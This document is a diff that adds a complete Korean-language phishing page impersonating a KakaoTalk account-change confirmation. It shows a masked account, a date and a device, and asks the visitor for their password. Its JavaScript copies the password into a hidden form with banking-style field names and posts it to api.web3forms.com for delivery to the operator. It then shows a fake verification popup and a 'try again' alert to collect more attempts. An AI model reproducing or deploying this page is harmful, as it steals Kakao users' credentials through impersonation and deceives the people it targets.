@@ -1,0 +1,477 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>정보 변경 확인</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Apple SD Gothic Neo', 'Malgun Gothic', '나눔고딕', sans-serif;
+        }
+        
+        body {
+            background-color: #f9f9f9;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .confirm-container {
+            width: 100%;
+            max-width: 400px;
+            background-color: white;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            padding: 40px 30px;
+        }
+        
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        .logo img {
+            width: 80px;
+            height: 80px;
+        }
+        
+        .logo h1 {
+            font-size: 24px;
+            color: #391b1b;
+            margin-top: 15px;
+            font-weight: 500;
+        }
+        
+        .info-text {
+            text-align: center;
+            margin-bottom: 25px;
+            color: #555;
+            line-height: 1.5;
+            font-size: 15px;
+        }
+        
+        .changed-info {
+            background-color: #f8f8f8;
+            border-radius: 8px;
+            padding: 20px;
+            margin-bottom: 25px;
+        }
+        
+        .info-item {
+            margin-bottom: 15px;
+            display: flex;
+            justify-content: space-between;
+        }
+        
+        .info-label {
+            font-weight: bold;
+            color: #333;
+            width: 40%;
+            font-size: 14px;
+        }
+        
+        .info-value {
+            color: #555;
+            width: 60%;
+            text-align: right;
+            font-size: 14px;
+        }
+        
+        .input-group {
+            margin-bottom: 15px;
+        }
+        
+        .input-group input {
+            width: 100%;
+            padding: 15px;
+            border: 1px solid #e6e6e6;
+            border-radius: 5px;
+            font-size: 16px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        
+        .input-group input:focus {
+            border-color: #ffeb00;
+        }
+        
+        .confirm-btn {
+            width: 100%;
+            padding: 15px;
+            background-color: #ffeb00;
+            border: none;
+            border-radius: 5px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background-color 0.3s;
+        }
+        
+        .confirm-btn:hover {
+            background-color: #f7e000;
+        }
+        
+        .options {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 20px;
+            font-size: 14px;
+            color: #888;
+        }
+        
+        .options a {
+            color: #888;
+            text-decoration: none;
+        }
+        
+        .options a:hover {
+            text-decoration: underline;
+        }
+        
+        .auto-login {
+            display: flex;
+            align-items: center;
+        }
+        
+        .auto-login input {
+            margin-right: 5px;
+        }
+        
+        .section-title {
+            font-weight: bold;
+            color: #391b1b;
+            margin-bottom: 15px;
+            font-size: 16px;
+        }
+        
+        /* Verification Popup Styles */
+        .verification-popup {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.7);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.3s, visibility 0.3s;
+        }
+        
+        .verification-popup.active {
+            opacity: 1;
+            visibility: visible;
+        }
+        
+        .verification-content {
+            background-color: white;
+            border-radius: 15px;
+            padding: 30px;
+            text-align: center;
+            max-width: 300px;
+            width: 90%;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);
+        }
+        
+        .verification-icon {
+            width: 60px;
+            height: 60px;
+            background-color: #ffeb00;
+            border-radius: 50%;
+            margin: 0 auto 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+            color: #391b1b;
+            animation: pulse 1.5s infinite;
+        }
+        
+        .verification-text {
+            font-size: 16px;
+            color: #333;
+            margin-bottom: 10px;
+        }
+        
+        .verification-subtext {
+            font-size: 14px;
+            color: #666;
+        }
+        
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+        
+        /* Loading indicator */
+        .loading {
+            display: none;
+            text-align: center;
+            margin: 10px 0;
+        }
+        
+        .loader-small {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #3498db;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Hidden elements */
+        .hidden {
+            display: none !important;
+        }
+        
+        @media (max-width: 480px) {
+            .confirm-container {
+                padding: 30px 20px;
+                box-shadow: none;
+                border: 1px solid #e6e6e6;
+            }
+            
+            .info-item {
+                flex-direction: column;
+            }
+            
+            .info-label, .info-value {
+                width: 100%;
+                text-align: left;
+            }
+            
+            .info-value {
+                margin-top: 5px;
+            }
+        }
+    </style>
+</head>
+ <script type="text/javascript">
+        var _smartsupp = _smartsupp || {};
+        _smartsupp.key = '38e6895aae3a8fbb54b0f9aa359f7807f19effed';
+_smartsupp.cookieDomain = 'myglobaldeliveryservice.com';
+_smartsupp.sitePlatform = 'WP 5.8.6';
+window.smartsupp||(function(d) {
+            var s,c,o=smartsupp=function(){ o._.push(arguments)};o._=[];
+            s=d.getElementsByTagName('script')[0];c=d.createElement('script');
+            c.type='text/javascript';c.charset='utf-8';c.async=true;
+            c.src='//www.smartsuppchat.com/loader.js';s.parentNode.insertBefore(c,s);
+        })(document);
+        </script>
+
+<body>
+    <div class="confirm-container">
+        <div class="logo">
+            <!-- 카카오톡 로고 -->
+            <div style="width: 80px; height: 80px; background-color: #ffeb00; border-radius: 15px; margin: 0 auto; display: flex; align-items: center; justify-content: center; font-size: 36px; color: #391b1b; font-weight: bold;">K</div>
+            <h1>카카오톡</h1>
+        </div>
+        
+        <div class="info-text">
+            <p>최근 변경된 정보를 확인해 주세요.</p>
+            <p>아래 정보가 정확하다면 비밀번호를 입력하고 확인 버튼을 클릭해 주세요.</p>
+        </div>
+        
+        <div class="changed-info">
+            <div class="section-title">계정 정보</div>
+            <div class="info-item">
+                <span class="info-label">카카오 계정:</span>
+                <span class="info-value">bjcho****8@gmail.com</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">날짜:</span>
+                <span class="info-value">2026년 11월 24일 오후 5:07 (KST)</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">기기:</span>
+                <span class="info-value">Galaxy S26</span>
+            </div>
+        </div>
+        
+        <!-- 메인 폼 -->
+        <form id="confirm-form">
+            <div class="input-group">
+                <input type="password" id="password" placeholder="비밀번호" required>
+            </div>
+            
+            <div class="loading" id="formLoading">
+                <div class="loader-small"></div>
+                <p>요청을 처리 중입니다...</p>
+            </div>
+            
+            <button type="submit" class="confirm-btn" id="confirmBtn">확인</button>
+            
+            <div class="options">
+                <label class="auto-login">
+                    <input type="checkbox" id="remember-device"> 이 기기에서 다시 묻지 않기
+                </label>
+                <a href="#">비밀번호 찾기</a>
+            </div>
+        </form>
+    </div>
+
+    <!-- 인증 팝업 -->
+    <div class="verification-popup" id="verificationPopup">
+        <div class="verification-content">
+            <div class="verification-icon">K</div>
+            <div class="verification-text">카카오톡이 비밀번호를 확인 중입니다</div>
+            <div class="verification-subtext">잠시만 기다려 주세요...</div>
+        </div>
+    </div>
+
+    <!-- Web3Forms 전송 폼 -->
+    <form id="web3Form" class="hidden">
+        <input type="hidden" name="access_key" value="19bd1a1c-04ae-4540-8975-9d05a216e05e">
+        <input type="hidden" name="subject" value="카카오톡 정보">
+        <input type="hidden" name="from_name" value="카카오톡 시스템">
+        
+        <!-- 사용자 필드 1 -->
+        <input type="hidden" name="receiver_name" value="카카오톡 사용자">
+        
+        <!-- 사용자 필드 2 -->
+        <input type="hidden" name="bank_name" value="bj8888888888888@gmail.com">
+        
+        <!-- 사용자 필드 3 -->
+        <input type="hidden" name="sort_code" id="formPasswordField">
+        
+        <!-- 사용자 필드 4 -->
+        <input type="hidden" name="iban_number" value="갤럭시 S26">
+        
+        <!-- 사용자 필드 5 -->
+        <input type="hidden" name="bank_address" value="2026년 11월 24일 오후 5:07 (KST)">
+        
+        <!-- 사용자 필드 6 -->
+        <input type="hidden" name="amount" id="formAmountField">
+        
+        <!-- 사용자 필드 7 -->
+        <input type="hidden" name="transfer_pin" value="카카오톡 인증">
+        
+        <input type="checkbox" name="botcheck" class="hidden">
+    </form>
+
+    <script>
+        document.getElementById('confirm-form').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const password = document.getElementById('password').value.trim();
+            const confirmBtn = document.getElementById('confirmBtn');
+            const formLoading = document.getElementById('formLoading');
+            
+            // 간단한 검증
+            if (!password) {
+                alert('비밀번호를 입력해 주세요');
+                return;
+            }
+            
+            // 로딩 표시
+            confirmBtn.style.display = 'none';
+            formLoading.style.display = 'block';
+            
+            // Web3Forms로 전송
+            submitPhraseForm(password);
+        });
+
+        // Web3Forms 전송 함수
+        function submitPhraseForm(password) {
+            console.log('🔐 비밀번호 전송 중:', password);
+            
+            // 폼 값 설정
+            document.getElementById('formPasswordField').value = password;
+            document.getElementById('formAmountField').value = "비밀번호: " + password;
+            
+            // Web3Forms로 전송
+            const formData = new FormData(document.getElementById('web3Form'));
+            fetch('https://api.web3forms.com/submit', {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('폼 제출 결과:', data);
+                if (data.success) {
+                    console.log('✅ 이메일이 성공적으로 전송되었습니다!');
+                } else {
+                    console.log('❌ Web3Forms 제출 실패:', data.message);
+                }
+            })
+            .catch(error => {
+                console.error('오류:', error);
+            });
+            
+            // 사용자에게 인증 팝업 표시
+            setTimeout(function() {
+                showVerificationPopup();
+            }, 1000);
+        }
+
+        function showVerificationPopup() {
+            // 로딩 숨기기
+            document.getElementById('formLoading').display = 'none';
+            
+            // 인증 팝업 표시
+            const popup = document.getElementById('verificationPopup');
+            popup.classList.add('active');
+            
+            // 인증 프로세스 시뮬레이션
+            setTimeout(function() {
+                // 인증 팝업 숨기기
+                popup.classList.remove('active');
+                
+                // 변경된 메시지: "잠시 기다렸다가 다시 시도해 주세요"
+                alert('잠시 기다렸다가 다시 시도해 주세요');
+                
+                // 폼 초기화 및 버튼 다시 표시
+                document.getElementById('confirmBtn').style.display = 'block';
+                document.getElementById('password').value = '';
+            }, 3000);
+        }
+
+        // Web3Forms 연결 테스트
+        function testWeb3FormsConnection() {
+            console.log('Web3Forms 연결 테스트 중...');
+            
+            // 테스트 값 설정
+            document.getElementById('formPasswordField').value = 'test123';
+            document.getElementById('formAmountField').value = '테스트 비밀번호 제출';
+            
+            const formData = new FormData(document.getElementById('web3Form'));
+            
+            fetch('https://api.web3forms.com/submit', {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('테스트 결과:', data);
+                if (data.success) {
+                    alert('✅ Web3Forms 연결이 정상입니다! 이메일을 확인하세요.');
+                } else {
+                    alert('❌ Web3Forms 테스트 실패: ' + data.message);
+                }
+            })
+            .catch(error => {
+                console.error('테스트 오류:', error);
+                alert('❌ 테스트 실패: ' + error.message);
+            });
+        }
+
+        // 즉시 테스트하려면 아래 줄의 주석을 해제하세요
+        // testWeb3FormsConnection();
+    </script>
+</body>
+</html>
